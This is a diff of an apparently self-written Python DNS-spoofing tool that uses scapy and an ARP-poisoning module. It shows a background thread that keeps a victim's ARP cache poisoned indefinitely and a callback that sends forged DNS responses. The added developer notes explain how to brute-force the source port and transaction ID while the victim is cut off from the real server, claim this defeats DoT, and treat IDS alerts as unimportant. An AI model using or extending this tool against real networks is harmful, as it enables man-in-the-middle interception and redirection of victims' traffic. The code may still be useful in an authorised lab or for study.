@@ -1,9 +1,12 @@
-from scapy.all import *
-
 import threading
+
+from scapy.all import *
 
 import arp_poisoning
 
+# Here is a part of what i think during development. Those are just notes and they might 
+# not actually be correct. This is so that i dont forget what i was thinking
+#
 # At first glance I am a bit lot with how i should do this. A few problems:
 # Q1: How often does the victim use normal DNS - no DoT and no DNSSEC, and what do do?
 # A1: It depends on how own the DNS implementaion is: a) if no sport randomization then
@@ -30,6 +33,13 @@ import arp_poisoning
 # For now assume no DoT
 #
 # To become in-path i will use the ARP poisoning to make myself the DNS server
+#
+#
+# Actually since I am using ARP poisoning to perform MitM attack the victim cant access
+# the actual DNS server so i have the TTL time to brute force the port and the TXID
+# since I dont have to race with the DNS server response. Test how long it takes.
+# In this way i can beat the DoT. ofc assuming no rate limiting and IDS alerts are
+# not important.
 
 
 def dns_callback(packet, ip_to_redirect_to, victim_IP):
@@ -54,6 +64,7 @@ def dns_callback(packet, ip_to_redirect_to, victim_IP):
         send(response, verbose=False)
         print("DNS response sent!")
 
+
 # This works only if no DoT and no DNSSEC.
 # Also i should be careful with the input for who i pretend to be in the arp poisoning
 # since the DNS Server who i pretend to be may or may not be inLAN.
@@ -66,13 +77,14 @@ def dns_spoofing(dns_conf):
     # Poison continuously in the background.
     # Force indefinite rounds so the victim's ARP cache stays poisoned for the whole capture.
     arp_conf = dict(dns_conf["arp_conf"])
+    # Just in case it gets somehow set to anything besides -1
     arp_conf["num_rounds"] = -1
 
     poisoner = threading.Thread(
         target=arp_poisoning.arp_attack,
         args=(arp_conf,),
         # die automatically when the main thread exits
-        daemon=True,  
+        daemon=True,
     )
     poisoner.start()
 
